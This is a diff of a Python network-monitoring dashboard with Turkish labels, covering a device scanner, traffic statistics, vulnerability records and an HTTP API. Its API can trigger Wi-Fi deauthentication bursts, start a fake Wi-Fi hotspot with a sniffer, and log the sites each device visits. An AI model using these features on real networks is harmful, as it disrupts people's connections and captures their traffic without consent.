+                    hs_net = ipaddress.ip_network(f"{fw.virtual_ip}/24", strict=False)
+                    if hs_net != self.net:
+                        networks.append(hs_net)
+                        insp = CTX.get("inspector")
+                        if insp and fw.virtual_iface:
+                            insp.attach_hotspot_sniffer(fw.virtual_iface)
+                except ValueError:
+                    pass
+
+            hosts = []
+            for n in networks:
+                hosts.extend(str(h) for h in n.hosts())
+
+            with ThreadPoolExecutor(64) as ex:
+                results = list(ex.map(lambda i: ping_once(i, 380), hosts))
+                ping_map = {ip: r for ip, r in zip(hosts, results) if r is not None}
+
+            ping_map[self.own_ip] = 0.0
+            arp = {}
+            for n in networks:
+                arp.update(read_arp(n))
+            if self.own_mac:
+                arp[self.own_ip] = self.own_mac
+
+            ips = sorted(arp, key=ipaddress.ip_address)
+            aliases = load_aliases()
+
+            def enrich(ip):
+                mac = arp[ip]
+                lat = ping_map.get(ip)
+                is_act = lat is not None
+                is_rogue_client = ip.startswith("192.168.137.") and not ip.endswith(".1")
+                c = self.cache.get(ip)
+                if not c or c["mac"] != mac:
+                    c = {"mac": mac, "vendor": vendor_of(mac),
+                         "hostname": hostname_of(ip), "ports": None, "title": ""}
+                if not c["hostname"] and is_act:
+                    c["hostname"] = hostname_of(ip)
+                if c["ports"] is None and is_act:
+                    c["ports"] = open_ports(ip)
+                    c["title"] = get_http_title(ip, c["ports"])
+                c["type"] = guess_type(ip, mac, c["vendor"], c["hostname"],
+                                       c["ports"] or [], c["title"],
+                                       self.gateway, self.own_ip)
+                self.cache[ip] = c
+                return ip, c, lat, is_act, is_rogue_client
+
+            with ThreadPoolExecutor(32) as ex:
+                rows = list(ex.map(enrich, ips))
+
+            now = datetime.now().isoformat(timespec="seconds")
+            new_devices = []
+            cur_active = set()
+
+            for ip, c, lat, is_act, is_rogue_client in rows:
+                mac = c["mac"]
+                alias = aliases.get(mac, "")
+                name = alias or c["hostname"] or c["vendor"]
+                if is_act:
+                    cur_active.add(mac)
+                if not self.first_scan:
+                    if mac not in self.known_macs:
+                        src_tag = " [SAHTE WI-FI]" if is_rogue_client else ""
+                        add_event("yeni", f"Yeni cihaz katıldı{src_tag}: {ip} ({mac}) - {name}")
+                    elif is_act and mac not in self.prev_active:
+                        add_event("bilgi", f"Cihaz çevrimiçi oldu: {ip} ({name})")
+                self.known_macs.add(mac)
+
+                new_devices.append({
+                    "ip": ip,
+                    "mac": mac,
+                    "alias": alias,
+                    "vendor": c["vendor"],
+                    "hostname": c["hostname"],
+                    "device_type": c["type"],
+                    "ports": c["ports"] or [],
+                    "ping_ms": round(lat, 1) if lat is not None else None,
+                    "active": is_act,
+                    "is_rogue_client": is_rogue_client,
+                    "last_seen": now,
+                })
+
+            if not self.first_scan:
+                for mac in self.prev_active - cur_active:
+                    old = next((d for d in self.devices if d["mac"] == mac), None)
+                    if old:
+                        add_event("uyarı", f"Cihaz ayrıldı: {old['ip']} ({old.get('alias') or old['hostname'] or old['vendor']})")
+
+            self.prev_active = cur_active
+            self.first_scan = False
+            self.devices = new_devices
+            self.last_scan = datetime.now()
+            self.save()
+        finally:
+            self.scanning = False
+
+    def save(self):
+        try:
+            os.makedirs(os.path.dirname(self.json_path) or ".", exist_ok=True)
+            with open(self.json_path, "w", encoding="utf-8") as f:
+                json.dump(self.devices, f, indent=4, ensure_ascii=False)
+        except OSError:
+            pass
+
+
+# ---------------------------------------------------------------- ölçümler
+class PingStats:
+    def __init__(self, label="", n=60):
+        self.label = label
+        self.h = deque(maxlen=n)
+        self.was_down = False
+        self.total_sent = 0
+        self.total_ok = 0
+
+    def add(self, v):
+        self.h.append(v)
+        self.total_sent += 1
+        if v is not None:
+            self.total_ok += 1
+        if self.label:
+            if v is None and not self.was_down:
+                self.was_down = True
+                add_event("uyarı", f"{self.label} ping yanıt vermiyor!")
+            elif v is not None and self.was_down:
+                self.was_down = False
+                add_event("bilgi", f"{self.label} ping bağlantısı düzeldi ({v:.0f} ms)")
+
+    def summary(self):
+        vals = [v for v in self.h if v is not None]
+        loss = (len(self.h) - len(vals)) / len(self.h) * 100 if self.h else 0
+        last = self.h[-1] if self.h else None
+        if not vals:
+            return last, None, None, None, loss
+        return last, sum(vals) / len(vals), min(vals), max(vals), loss
+
+
+class Traffic:
+    def __init__(self, iface):
+        c = psutil.net_io_counters(pernic=True).get(iface)
+        if c is None:
+            raise RuntimeError(f"Arayüz bulunamadı: {iface}")
+        self.iface = iface
+        self.start = (c.bytes_recv, c.bytes_sent)
+        self.prev = (c.bytes_recv, c.bytes_sent, time.monotonic())
+        self.down, self.up = deque(maxlen=60), deque(maxlen=60)
+        self.cur_d = self.cur_u = self.peak_d = self.peak_u = 0.0
+        self.tot_d = self.tot_u = 0
+
+    def update(self):
+        c = psutil.net_io_counters(pernic=True).get(self.iface)
+        if c is None:
+            return 0.0
+        now = time.monotonic()
+        dt = now - self.prev[2]
+        if dt > 0:
+            self.cur_d = max(0, c.bytes_recv - self.prev[0]) * 8 / 1e6 / dt
+            self.cur_u = max(0, c.bytes_sent - self.prev[1]) * 8 / 1e6 / dt
+            self.peak_d = max(self.peak_d, self.cur_d)
+            self.peak_u = max(self.peak_u, self.cur_u)
+            self.down.append(self.cur_d)
+            self.up.append(self.cur_u)
+        self.prev = (c.bytes_recv, c.bytes_sent, now)
+        self.tot_d = c.bytes_recv - self.start[0]
+        self.tot_u = c.bytes_sent - self.start[1]
+        return dt
+
+
+_conn_cache = [0, 0]
+
+
+def conn_count():
+    if time.monotonic() - _conn_cache[0] > 4:
+        try:
+            _conn_cache[1] = sum(1 for c in psutil.net_connections("inet")
+                                 if c.status == "ESTABLISHED")
+        except Exception:
+            pass
+        _conn_cache[0] = time.monotonic()
+    return _conn_cache[1]
+
+
+def ping_loop(stats, ip, stop, interval=2.0):
+    while not stop.is_set():
+        t0 = time.monotonic()
+        stats.add(ping_once(ip, 1000))
+        stop.wait(max(0.0, interval - (time.monotonic() - t0)))
+
+
+# ---------------------------------------------------------------- web paneli & API
+def stats_dict(s):
+    last, avg, mn, mx, loss = s.summary()
+    return {"last": last, "avg": avg, "min": mn, "max": mx, "loss": loss,
+            "total_sent": s.total_sent, "total_ok": s.total_ok}
+
+
+def api_data():
+    t, sc, insp, fw = CTX["traffic"], CTX["scanner"], CTX.get("inspector"), CTX.get("fake_wifi")
+    aliases = load_aliases()
+    custom_types = load_device_types()
+    all_vulns = load_vulns()
+    devs = []
+    global_apps = Counter()
+
+    for d in sc.devices:
+        item = dict(d)
+        ip = d["ip"]
+        item["alias"] = aliases.get(d["mac"], d.get("alias", ""))
+        custom_t = custom_types.get(d["mac"].upper().replace(":", "-"), "")
+        if custom_t:
+            item["device_type"] = custom_t
+            item["type_is_custom"] = True
+        else:
+            item["type_is_custom"] = False
+        item["display_name"] = item["alias"] or d.get("hostname") or d["device_type"]
+        mode_info = insp.modes.get(ip) if insp else None
+        item["control_mode"] = mode_info["mode"] if mode_info else "normal"
+        item["blocked_domains"] = sorted(list(insp.blocked_domains.get(ip, []))) if insp else []
+        st = insp.dev_stats.get(ip) if insp else None
+        if st:
+            item["rx_bytes"] = st["rx"]
+            item["tx_bytes"] = st["tx"]
+            item["down_kbps"] = st["down_kbps"]
+            item["up_kbps"] = st["up_kbps"]
+            item["peak_down_kbps"] = st["peak_down_kbps"]
+            item["peak_up_kbps"] = st["peak_up_kbps"]
+            item["current_app"] = st["current_app"]
+            item["history"] = list(st["history"])
+            item["timeline"] = list(st["timeline"])[:60]
+            item["recent_sites"] = list(st["sites"])[:50]
+            item["remote_ips"] = list(st["remote_ips"])[:20]
+            global_apps.update(st["app_hits"])
+        else:
+            item["rx_bytes"] = 0
+            item["tx_bytes"] = 0
+            item["down_kbps"] = 0.0
+            item["up_kbps"] = 0.0
+            item["peak_down_kbps"] = 0.0
+            item["peak_up_kbps"] = 0.0
+            item["current_app"] = "-"
+            item["history"] = []
+            item["timeline"] = []
+            item["recent_sites"] = []
+            item["remote_ips"] = []
+        dev_mac = d["mac"].upper().replace(":", "-")
+        dev_vulns = [v for v in all_vulns if v.get("mac") == dev_mac or (not v.get("mac") and v.get("ip") == ip)]
+        open_v = [v for v in dev_vulns if v.get("status") == "Açık"]
+        item["vulns"] = dev_vulns
+        item["open_vuln_count"] = len(open_v)
+        item["has_critical_vuln"] = any(v.get("severity") in ("Kritik", "Yüksek") for v in open_v)
+        devs.append(item)
+
+    return {
+        "iface": t.iface, "network": str(sc.net), "own_ip": sc.own_ip,
+        "gateway": sc.gateway, "target": CTX["target"],
+        "has_scapy": HAS_SCAPY,
+        "time": datetime.now().strftime("%H:%M:%S"),
+        "scanning": sc.scanning,
+        "last_scan": (sc.last_scan.strftime("%H:%M:%S")
+                      if sc.last_scan else None),
+        "fake_wifi": {
+            "active": fw.active if fw else False,
+            "ssid": fw.ssid if fw else "",
+            "password": fw.password if fw else "",
+            "virtual_iface": fw.virtual_iface if fw else None,
+            "virtual_ip": fw.virtual_ip if fw else None,
+        },
+        "traffic": {
+            "down": t.cur_d, "up": t.cur_u,
+            "peak_down": t.peak_d, "peak_up": t.peak_u,
+            "total_down": t.tot_d, "total_up": t.tot_u,
+            "connections": conn_count(),
+        },
+        "ping": {"gateway": stats_dict(CTX["gw"]),
+                 "internet": stats_dict(CTX["net"])},
+        "history": list(CTX["history"]),
+        "devices": devs,
+        "top_apps": [{"app": k, "count": v} for k, v in global_apps.most_common(8)],
+        "events": list(EVENTS)[:120],
+        "dns_logs": list(DNS_LOGS)[:250],
+        "vulns": all_vulns,
+    }
+
+
+def export_devices_csv():
+    sc = CTX.get("scanner")
+    insp = CTX.get("inspector")
+    aliases = load_aliases()
+    buf = io.StringIO()
+    w = csv.writer(buf)
+    w.writerow(["IP Adresi", "Ozel Isim", "Cihaz Turu", "MAC Adresi", "Uretici",
+                "Hostname", "Acik Portlar", "Ping (ms)", "Durum",
+                "Kontrol Modu", "Toplam Veri (Bytes)", "Son Gorulme"])
+    devices = list(sc.devices) if sc else []
+    for d in devices:
+        mode_info = insp.modes.get(d["ip"]) if insp else None
+        control_mode = mode_info["mode"] if mode_info else "normal"
+        st = insp.dev_stats.get(d["ip"]) if insp else None
+        total_bytes = (st["rx"] + st["tx"]) if st else 0
+        alias = aliases.get(d["mac"], d.get("alias", ""))
+        w.writerow([
+            d.get("ip", ""), alias, d.get("device_type", ""),
+            d.get("mac", ""), d.get("vendor", ""), d.get("hostname", ""),
+            " ".join(str(p) for p in d.get("ports", [])),
+            d.get("ping_ms", ""), "Aktif" if d.get("active") else "Pasif",
+            control_mode, total_bytes, d.get("last_seen", ""),
+        ])
+    return buf.getvalue().encode("utf-8-sig")
+
+
+def export_dns_csv():
+    buf = io.StringIO()
+    w = csv.writer(buf)
+    w.writerow(["Zaman", "Cihaz IP", "Cihaz Adi", "Site (Temiz)", "Platform", "Ham Domain", "Durum/Protokol"])
+    for item in DNS_LOGS:
+        w.writerow([item["time"], item["ip"], item.get("device_name", ""),
+                    item.get("site", ""), item.get("brand", ""),
+                    item.get("raw_domain", ""), item["proto"]])
+    return buf.getvalue().encode("utf-8-sig")
+
+
+
+
+def export_vulns_csv():
+    buf = io.StringIO()
+    w = csv.writer(buf)
+    w.writerow(["Tarih", "IP Adresi", "MAC Adresi", "Port", "Servis", "Sürüm", "CVE / Kod", "Risk Seviyesi", "Durum", "Çözüm / Yama Notu", "Son Güncelleme"])
+    for v in load_vulns():
+        w.writerow([
+            v.get("created_at", ""), v.get("ip", ""), v.get("mac", ""),
+            v.get("port", ""), v.get("service", ""), v.get("version", ""),
+            v.get("cve", ""), v.get("severity", ""), v.get("status", ""),
+            v.get("note", ""), v.get("updated_at", "")
+        ])
+    return buf.getvalue().encode("utf-8-sig")
+
+
+class Handler(BaseHTTPRequestHandler):
+    def log_message(self, *a):
+        pass
+
+    def _send(self, code, body, ctype, extra_headers=None):
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(body)))
+        self.send_header("Cache-Control", "no-store")
+        if extra_headers:
+            for k, v in extra_headers.items():
+                self.send_header(k, v)
+        self.end_headers()
+        self.wfile.write(body)
+
+    def do_GET(self):
+        path = self.path.split("?")[0]
+        try:
+            if path == "/":
+                self._send(200, DASHBOARD_HTML.encode("utf-8"),
+                           "text/html; charset=utf-8")
+            elif path == "/api/data":
+                body = json.dumps(api_data(), ensure_ascii=False)
+                self._send(200, body.encode("utf-8"),
+                           "application/json; charset=utf-8")
+            elif path == "/api/export_devices.csv":
+                data_csv = export_devices_csv()
+                self._send(200, data_csv, "text/csv; charset=utf-8",
+                           {"Content-Disposition": "attachment; filename=netguard_cihaz_listesi.csv"})
+            elif path == "/api/export_dns.csv":
+                data_csv = export_dns_csv()
+                self._send(200, data_csv, "text/csv; charset=utf-8",
+                           {"Content-Disposition": "attachment; filename=netguard_ziyaret_edilen_siteler.csv"})
+            elif path == "/api/export_vulns.csv":
+                data_csv = export_vulns_csv()
+                self._send(200, data_csv, "text/csv; charset=utf-8",
+                           {"Content-Disposition": "attachment; filename=netguard_zafiyet_yama_raporu.csv"})
+            else:
+                self._send(404, b"Not found", "text/plain")
+        except (BrokenPipeError, ConnectionError):
+            pass
+        except Exception as e:
+            try:
+                self._send(500, str(e).encode("utf-8"), "text/plain")
+            except Exception:
+                pass
+
+    def do_POST(self):
+        path = self.path.split("?")[0]
+        try:
+            length = int(self.headers.get("Content-Length", 0))
+            payload = json.loads(self.rfile.read(length).decode("utf-8")) if length else {}
+            insp = CTX.get("inspector")
+            fw = CTX.get("fake_wifi")
+
+            if path == "/api/device_mode" and insp:
+                ok, msg = insp.set_mode(payload.get("ip"), payload.get("mac", ""), payload.get("mode", "normal"))
+                res = json.dumps({"ok": ok, "msg": msg}, ensure_ascii=False).encode("utf-8")
+                self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+            elif path == "/api/deauth" and insp:
+                ok, msg = insp.send_deauth_burst(payload.get("mac", ""), payload.get("bssid"))
+                res = json.dumps({"ok": ok, "msg": msg}, ensure_ascii=False).encode("utf-8")
+                self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+            elif path == "/api/deep_scan":
+                ip = payload.get("ip", "")
+                data = deep_scan_device(ip)
+                res = json.dumps({"ok": True, "data": data}, ensure_ascii=False).encode("utf-8")
+                self._send(200, res, "application/json; charset=utf-8")
+            elif path == "/api/domain_block" and insp:
+                ok, msg = insp.toggle_domain_block(payload.get("ip"), payload.get("domain", ""), payload.get("action", "add"))
+                res = json.dumps({"ok": ok, "msg": msg}, ensure_ascii=False).encode("utf-8")
+                self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+            elif path == "/api/fake_wifi" and fw:
+                action = payload.get("action", "status")
+                if action == "start":
+                    ok, msg = fw.start(payload.get("ssid", ""), payload.get("password", ""))
+                elif action == "stop":
+                    ok, msg = fw.stop()
+                else:
+                    ok, msg = True, "Durum güncellendi"
+                st = fw.get_status()
+                res = json.dumps({"ok": ok, "msg": msg, "status": st}, ensure_ascii=False).encode("utf-8")
+                self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+            elif path == "/api/device_alias":
+                save_alias(payload.get("mac", ""), payload.get("alias", ""))
+                res = json.dumps({"ok": True, "msg": "Cihaz adı kaydedildi"}, ensure_ascii=False).encode("utf-8")
+                self._send(200, res, "application/json; charset=utf-8")
+            elif path == "/api/device_type":
+                save_device_type(payload.get("mac", ""), payload.get("device_type", ""))
+                res = json.dumps({"ok": True, "msg": "Cihaz türü kaydedildi"}, ensure_ascii=False).encode("utf-8")
+                self._send(200, res, "application/json; charset=utf-8")
+            elif path == "/api/wol":
+                ok, msg = send_wol(payload.get("mac", ""))
+                res = json.dumps({"ok": ok, "msg": msg}, ensure_ascii=False).encode("utf-8")
+                self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+            elif path == "/api/cve_search":
+                q = payload.get("query", "")
+                ok, msg, total, items = search_nvd_cves(q, limit=8)
+                res = json.dumps({
+                    "ok": ok, "msg": msg, "query": q, "total": total, "items": items
+                }, ensure_ascii=False).encode("utf-8")
+                self._send(200 if ok else 502, res, "application/json; charset=utf-8")
+            elif path == "/api/vulns":
+                action = payload.get("action", "add")
+                if action == "add":
+                    rec = add_vuln_record(
+                        payload.get("ip", ""), payload.get("mac", ""),
+                        payload.get("port", ""), payload.get("service", ""),
+                        payload.get("version", ""), payload.get("cve", ""),
+                        payload.get("severity", "Orta"), payload.get("note", "")
+                    )
+                    res = json.dumps({"ok": True, "msg": "Zafiyet/yama kaydı eklendi", "record": rec}, ensure_ascii=False).encode("utf-8")
+                    self._send(200, res, "application/json; charset=utf-8")
+                elif action == "status":
+                    ok, msg = update_vuln_status(payload.get("id", ""), payload.get("status", "Yamalandı"))
+                    res = json.dumps({"ok": ok, "msg": msg}, ensure_ascii=False).encode("utf-8")
+                    self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+                elif action == "delete":
+                    ok, msg = delete_vuln_record(payload.get("id", ""))
+                    res = json.dumps({"ok": ok, "msg": msg}, ensure_ascii=False).encode("utf-8")
+                    self._send(200 if ok else 400, res, "application/json; charset=utf-8")
+                else:
+                    self._send(400, b'{"ok":false,"msg":"Gecersiz islem"}', "application/json")
+            elif path == "/api/scan_now":
+                sc = CTX.get("scanner")
+                if sc and not sc.scanning:
+                    threading.Thread(target=sc.scan, daemon=True).start()
+                res = json.dumps({"ok": True, "msg": "Tarama tetiklendi"}, ensure_ascii=False).encode("utf-8")
+                self._send(200, res, "application/json; charset=utf-8")
+            else:
+                self._send(404, b"Not found", "text/plain")
+        except Exception as e:
+            res = json.dumps({"ok": False, "msg": str(e)}, ensure_ascii=False).encode("utf-8")
+            self._send(500, res, "application/json; charset=utf-8")
+
+
+def start_web(host, port):
+    server = ThreadingHTTPServer((host, port), Handler)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    return server
+
+
+# ---------------------------------------------------------------- GELİŞMİŞ UI / UX DASHBOARD v5
+DASHBOARD_HTML = r"""<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>NetGuard SOC v5 — Sahte Wi-Fi, Derin Cihaz Analizi & Ağ Kontrol Merkezi</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#06080f; --sidebar:#090d16; --panel:#0d1321; --panel-2:#121a2d;
+  --surface-hover:#162038;
+  --border:rgba(148,163,184,0.11); --border-hi:rgba(148,163,184,0.24);
+  --text:#f1f5f9; --muted:#94a3b8; --dim:#64748b;
+  --cyan:#38bdf8; --indigo:#818cf8; --violet:#c084fc; --green:#34d399; --red:#fb7185; --amber:#fbbf24;
+  --shadow:0 10px 30px -12px rgba(0,0,0,0.65);
+  --shadow-sm:0 2px 8px -2px rgba(0,0,0,0.45);
+  --radius:14px; --radius-sm:9px;
+}
+*{box-sizing:border-box;scrollbar-width:thin;scrollbar-color:#26344f transparent}
+body{
+  margin:0;background:var(--bg);
+  background-image:radial-gradient(ellipse 80% 50% at 50% -20%, rgba(56,189,248,0.07), transparent);
+  color:var(--text);
+  font-family:'Inter',-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif;
+  display:flex;min-height:100vh;overflow-x:hidden;line-height:1.5;
+  -webkit-font-smoothing:antialiased;text-rendering:optimizeLegibility;
+}
+h1,h2,h3{letter-spacing:-0.025em}
+svg.ico{width:15px;height:15px;stroke:currentColor;fill:none;stroke-width:1.85;stroke-linecap:round;stroke-linejoin:round;flex-shrink:0;vertical-align:middle}
+svg.ico-sm{width:13px;height:13px}
+svg.ico-lg{width:18px;height:18px}
+
+/* --- SIDEBAR --- */
+.sidebar{
+  width:264px;background:var(--sidebar);border-right:1px solid var(--border);
+  display:flex;flex-direction:column;padding:18px 14px 16px;
+  position:fixed;top:0;bottom:0;left:0;z-index:20;
+}
+.brand{display:flex;align-items:center;gap:11px;padding:4px 6px 16px;border-bottom:1px solid var(--border)}
+.brand-icon{
+  width:38px;height:38px;border-radius:10px;flex-shrink:0;
+  background:linear-gradient(135deg,#0ea5e9,#6366f1);
+  display:grid;place-items:center;font-weight:800;font-size:14.5px;color:#fff;
+  box-shadow:0 0 22px rgba(56,189,248,0.28), inset 0 1px 0 rgba(255,255,255,0.25);
+}
+.brand-info{min-width:0;flex:1}
+.brand-head{display:flex;align-items:center;gap:6px}
+.brand-title{font-weight:700;font-size:15px;letter-spacing:-0.02em;white-space:nowrap}
+.brand-ver{
+  font-size:9.5px;font-weight:700;color:var(--cyan);
+  background:rgba(56,189,248,0.12);border:1px solid rgba(56,189,248,0.28);
+  padding:1px 5.5px;border-radius:5px;line-height:1.3;
+}
+.brand-sub{font-size:10px;color:var(--muted);letter-spacing:0.06em;text-transform:uppercase;margin-top:2px;font-weight:600;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+
+.nav-section-lbl{
+  font-size:10px;font-weight:600;letter-spacing:0.08em;text-transform:uppercase;
+  color:var(--dim);padding:14px 10px 6px;user-select:none;
+}
+.nav{display:flex;flex-direction:column;gap:3px;flex:1;overflow-y:auto}
+.nav-item{
+  position:relative;display:flex;align-items:center;justify-content:space-between;gap:8px;
+  padding:9.5px 11px;border-radius:10px;color:var(--muted);cursor:pointer;
+  font-size:13px;font-weight:500;transition:all .16s ease;border:1px solid transparent;
+  min-height:40px;
+}
+.nav-text{display:inline-flex;align-items:center;gap:10px;min-width:0;flex:1}
+.nav-label{white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.nav-item:hover{background:rgba(255,255,255,0.035);color:var(--text)}
+.nav-item.active{
+  background:rgba(56,189,248,0.10);color:var(--cyan);
+  border-color:rgba(56,189,248,0.24);font-weight:600;
+}
+.nav-item.active::before{
+  content:"";position:absolute;left:-14px;top:22%;bottom:22%;width:3px;
+  border-radius:0 4px 4px 0;background:var(--cyan);box-shadow:0 0 10px var(--cyan);
+}
+.nav-badge{
+  background:rgba(148,163,184,0.12);color:var(--muted);font-size:10px;
+  padding:2.5px 7px;border-radius:99px;font-weight:600;font-variant-numeric:tabular-nums;
+  white-space:nowrap;flex-shrink:0;line-height:1.25;letter-spacing:0.02em;
+}
+.nav-badge.live{background:rgba(52,211,153,0.16);color:var(--green);border:1px solid rgba(52,211,153,0.3)}
+.nav-badge.off{background:rgba(100,116,139,0.12);color:var(--dim)}
+.nav-item.active .nav-badge{background:rgba(56,189,248,0.22);color:var(--cyan);border:1px solid rgba(56,189,248,0.4)}
+
+.sys-box{
+  background:rgba(13,19,33,0.8);border:1px solid var(--border);
+  border-radius:12px;padding:11px 13px;font-size:11px;color:var(--muted);line-height:1.6;
+  margin-top:12px;
+}
+.sys-head{
+  display:flex;align-items:center;justify-content:space-between;
+  font-size:10px;font-weight:700;letter-spacing:0.08em;text-transform:uppercase;
+  color:var(--dim);padding-bottom:7px;margin-bottom:5px;border-bottom:1px solid rgba(255,255,255,0.05);
+}
+.sys-row{display:flex;justify-content:space-between;align-items:center;gap:8px;padding:3px 0}
+.sys-row+.sys-row{border-top:1px solid rgba(255,255,255,0.035)}
+.sys-val{color:var(--text);font-family:'JetBrains Mono',Consolas,monospace;font-size:10.5px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;max-width:148px}
+.sys-val.ok{color:var(--green)}
+.sys-val.ok::before{content:"";display:inline-block;width:6px;height:6px;border-radius:50%;background:var(--green);margin-right:5px;box-shadow:0 0 6px var(--green);vertical-align:middle}
+.sys-val.warn{color:var(--amber)}
+
+/* --- MAIN & TOPBAR --- */
+.main{margin-left:264px;flex:1;padding:24px 30px;max-width:calc(100vw - 264px)}
+.topbar{
+  display:flex;justify-content:space-between;align-items:center;gap:16px;flex-wrap:wrap;
+  margin:-24px -30px 22px;padding:16px 30px;position:sticky;top:0;z-index:15;
+  background:rgba(6,8,15,0.82);backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);
+  border-bottom:1px solid var(--border);
+}
+.page-title{font-size:19.5px;font-weight:700;margin:0}
+.page-sub{color:var(--muted);font-size:12px;margin-top:3px}
+.top-actions{display:flex;align-items:center;gap:8px;flex-wrap:wrap}
+.status-pill{
+  display:inline-flex;align-items:center;gap:8px;
+  background:rgba(13,19,33,0.9);border:1px solid var(--border);
+  padding:7px 14px;border-radius:99px;font-size:11.5px;font-weight:600;letter-spacing:0.02em;
+}
+.dot{width:8px;height:8px;border-radius:50%;background:var(--green);box-shadow:0 0 10px var(--green);animation:pulseDot 2.2s infinite}
+.dot.off{background:var(--amber);box-shadow:0 0 10px var(--amber);animation:none}
+@keyframes pulseDot{0%,100%{opacity:1;transform:scale(1)}50%{opacity:.55;transform:scale(0.88)}}
+
+/* --- KPI CARDS --- */
+.kpi-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));gap:14px;margin-bottom:20px}
+.kpi{
+  background:linear-gradient(180deg, rgba(18,26,45,0.65) 0%, var(--panel) 100%);
+  border:1px solid var(--border);border-radius:var(--radius);padding:16px 18px;
+  position:relative;overflow:hidden;box-shadow:var(--shadow-sm);
+  transition:transform .16s ease,border-color .16s ease,box-shadow .16s ease;
+}
+.kpi::after{content:"";position:absolute;top:0;left:0;right:0;height:1.5px;background:linear-gradient(90deg,transparent,rgba(56,189,248,0.45),transparent)}
+.kpi:hover{border-color:var(--border-hi);transform:translateY(-2px);box-shadow:var(--shadow)}
+.kpi-lbl{color:var(--muted);font-size:11.5px;font-weight:500;display:flex;justify-content:space-between;align-items:center}
+.kpi-val{font-size:22.5px;font-weight:700;margin:8px 0 4px;letter-spacing:-0.03em;font-variant-numeric:tabular-nums}
+.kpi-sub{font-size:11.5px;color:var(--dim);font-weight:500;font-variant-numeric:tabular-nums}
+
+.c-green{color:var(--green)} .c-cyan{color:var(--cyan)} .c-amber{color:var(--amber)} .c-red{color:var(--red)} .c-indigo{color:var(--indigo)} .c-violet{color:var(--violet)} .c-dim{color:var(--dim)}
+
+/* --- PANELS --- */
+.grid-2{display:grid;grid-template-columns:repeat(auto-fit,minmax(440px,1fr));gap:18px;margin-bottom:20px}
+.grid-focus{display:grid;grid-template-columns:1.2fr 1fr;gap:18px;margin-bottom:20px}
+.panel{
+  background:var(--panel);border:1px solid var(--border);border-radius:var(--radius);
+  padding:20px;box-shadow:var(--shadow);transition:border-color .16s ease;
+}
+.panel:hover{border-color:var(--border-hi)}
+.panel-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:14px;flex-wrap:wrap;gap:10px}
+.panel-title{font-size:14.5px;font-weight:600;margin:0;display:inline-flex;align-items:center;gap:8px;color:var(--text)}
+.panel-title svg.ico{color:var(--cyan)}
+.panel-hint{font-size:11.5px;color:var(--muted);margin-top:2px}
+canvas{width:100%;height:205px;display:block;border-radius:8px}
+.panel .feed::-webkit-scrollbar, .table-wrap::-webkit-scrollbar{height:6px;width:6px}
+.panel .feed::-webkit-scrollbar-thumb, .table-wrap::-webkit-scrollbar-thumb{background:#283755;border-radius:99px}
+
+.bar-list{display:flex;flex-direction:column;gap:9px}
+.bar-row{background:#090e1a;border:1px solid var(--border);border-radius:10px;padding:10px 13px;transition:border-color .15s}
+.bar-row:hover{border-color:var(--border-hi)}
+.bar-top{display:flex;justify-content:space-between;font-size:12px;margin-bottom:6px;font-variant-numeric:tabular-nums}
+.bar-track{height:6px;background:rgba(148,163,184,0.12);border-radius:99px;overflow:hidden}
+.bar-fill{height:100%;background:linear-gradient(90deg,var(--cyan),var(--indigo));border-radius:99px;transition:width .35s ease}
+
+.density-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:14px}
+.density-item{background:#090e1a;border:1px solid var(--border);border-radius:11px;padding:14px 16px}
+.density-lbl{font-size:12px;color:var(--muted);display:flex;justify-content:space-between;align-items:center;margin-bottom:8px;gap:6px}
+.density-sub{font-size:11px;color:var(--dim);margin-top:6px;font-variant-numeric:tabular-nums}
+.density-big{font-size:25px;font-weight:700;font-variant-numeric:tabular-nums}
+.density-item .bar-track{height:7px}
+
+/* --- INPUTS & FILTERS --- */
+.toolbar{display:flex;gap:8px;margin-bottom:16px;flex-wrap:wrap;align-items:center;position:relative}
+.search-input, select.dev-select{
+  flex:1;min-width:210px;background:#080c17;border:1px solid var(--border);
+  color:var(--text);padding:9px 13px 9px 36px;border-radius:var(--radius-sm);
+  font-size:12.5px;outline:none;transition:border-color .15s,box-shadow .15s;
+  background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='14' height='14' viewBox='0 0 24 24' fill='none' stroke='%2364748b' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'><circle cx='11' cy='11' r='8'/><line x1='21' y1='21' x2='16.65' y2='16.65'/></svg>");
+  background-repeat:no-repeat;background-position:12px center;
+}
+select.dev-select{padding-left:13px;background-image:none;cursor:pointer}
+.search-input:focus, select.dev-select:focus{border-color:rgba(56,189,248,0.65);box-shadow:0 0 0 3px rgba(56,189,248,0.12)}
+.filter-btn{
+  background:#0a101f;border:1px solid var(--border);color:var(--muted);
+  padding:8px 13px;border-radius:var(--radius-sm);font-size:12px;cursor:pointer;
+  font-weight:500;transition:all .15s ease;display:inline-flex;align-items:center;gap:6px;
+}
+.filter-btn:hover{color:var(--text);border-color:var(--border-hi);background:#10192e}
+.filter-btn.active{
+  background:rgba(56,189,248,0.12);color:var(--cyan);
+  border-color:rgba(56,189,248,0.45);font-weight:600;
+  box-shadow:inset 0 1px 0 rgba(56,189,248,0.15);
+}
+.dev-count-hint{font-size:11.5px;color:var(--dim);margin-left:auto;font-variant-numeric:tabular-nums}
